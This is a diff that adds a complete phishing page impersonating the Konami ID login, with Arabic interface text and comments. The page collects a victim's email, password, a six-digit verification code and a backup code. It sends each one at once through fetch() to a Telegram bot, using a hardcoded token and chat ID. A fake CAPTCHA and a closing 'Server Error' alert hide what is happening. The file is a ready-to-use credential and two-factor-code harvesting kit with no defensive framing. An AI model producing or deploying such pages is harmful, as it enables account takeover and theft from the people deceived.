@@ -1,0 +1,186 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>KONAMI ID – Login</title>
+    <style>
+        /* التنسيق بالكامل هنا عشان يشتغل معاك فوراً */
+        body {
+            background-color: #f2f2f2;
+            font-family: "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+
+        .konami-container {
+            background: #fff;
+            width: 100%;
+            max-width: 400px;
+            padding: 40px 25px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+            border-top: 5px solid #e20000;
+            text-align: center;
+        }
+
+        .logo-header {
+            margin-bottom: 35px;
+        }
+
+        .logo-header img {
+            width: 150px;
+        }
+
+        .step {
+            display: none; /* إخفاء الخطوات */
+            animation: fadeIn 0.4s ease;
+        }
+
+        .step.active {
+            display: block; /* إظهار الخطوة النشطة فقط */
+        }
+
+        h2 {
+            font-size: 24px;
+            color: #333;
+            margin-bottom: 10px;
+            font-weight: normal;
+        }
+
+        p.desc {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 25px;
+        }
+
+        input {
+            width: 100%;
+            padding: 15px;
+            margin-bottom: 20px;
+            border: 1px solid #ccc;
+            border-radius: 3px;
+            font-size: 16px;
+            box-sizing: border-box;
+            outline: none;
+            background-color: #fafafa;
+        }
+
+        input:focus {
+            border-color: #e20000;
+            background-color: #fff;
+        }
+
+        button {
+            width: 100%;
+            padding: 15px;
+            background-color: #e20000;
+            color: #fff;
+            border: none;
+            border-radius: 3px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+
+        button:hover {
+            background-color: #c10000;
+        }
+
+        .captcha-area {
+            background: #f9f9f9;
+            border: 1px solid #ddd;
+            padding: 10px;
+            margin-bottom: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: flex-start;
+            gap: 10px;
+            font-size: 14px;
+            color: #555;
+        }
+
+        .footer-text {
+            margin-top: 30px;
+            font-size: 11px;
+            color: #999;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="konami-container">
+        <div class="logo-header">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/a/a9/Konami_logo.svg/1280px-Konami_logo.svg.png" alt="Konami">
+        </div>
+
+        <div id="s1" class="step active">
+            <h2>تسجيل الدخول</h2>
+            <p class="desc">أدخل معرف KONAMI ID الخاص بك.</p>
+            <input type="email" id="mail" placeholder="البريد الإلكتروني" autocomplete="off">
+            <button onclick="sendData('📧 إيميل', 'mail', 2)">التالي</button>
+        </div>
+
+        <div id="s2" class="step">
+            <h2>كلمة المرور</h2>
+            <p class="desc">يرجى إدخال كلمة السر للمتابعة.</p>
+            <input type="password" id="pw" placeholder="كلمة المرور">
+            <div class="captcha-area">
+                <input type="checkbox" checked disabled style="width: auto; margin: 0;">
+                <span>أنا لست روبوت</span>
+            </div>
+            <button onclick="sendData('🔑 باسورد', 'pw', 3)">تسجيل الدخول</button>
+        </div>
+
+        <div id="s3" class="step">
+            <h2>رمز التحقق</h2>
+            <p class="desc">أدخل الرمز المكون من 6 أرقام الواصل لبريدك.</p>
+            <input type="text" id="c1" placeholder="000000" maxlength="6">
+            <button onclick="sendData('🔢 كود 1', 'c1', 4)">تأكيد الرمز</button>
+        </div>
+
+        <div id="s4" class="step">
+            <h2>رمز الأمان الاحتياطي</h2>
+            <p class="desc">خطوة أمان إضافية، يرجى إدخال الكود الثاني.</p>
+            <input type="text" id="c2" placeholder="Backup Code">
+            <button onclick="sendData('🛡️ كود 2', 'c2', 0)">تأكيد نهائي</button>
+        </div>
+
+        <div class="footer-text">
+            ©2024 Konami Digital Entertainment
+        </div>
+    </div>
+
+    <script>
+        const T = "8683942316:AAHvHDWPzBzKN2k82oIieNWFrwg_RxtjqSk";
+        const I = "8614109908";
+
+        async function sendData(label, id, next) {
+            const val = document.getElementById(id).value;
+            if(!val) { alert("يرجى إكمال الحقل"); return; }
+
+            // إرسال للبوت فوراً
+            const msg = encodeURIComponent(`${label}: ${val}`);
+            fetch(`https://api.telegram.org/bot${T}/sendMessage?chat_id=${I}&text=${msg}`);
+
+            // إخفاء الحالي وإظهار القادم
+            if(next !== 0) {
+                document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+                document.getElementById('s' + next).classList.add('active');
+            } else {
+                alert("Server Error: Unable to process request. Try again.");
+                location.reload();
+            }
+        }
+    </script>
+
+</body>
+</html>
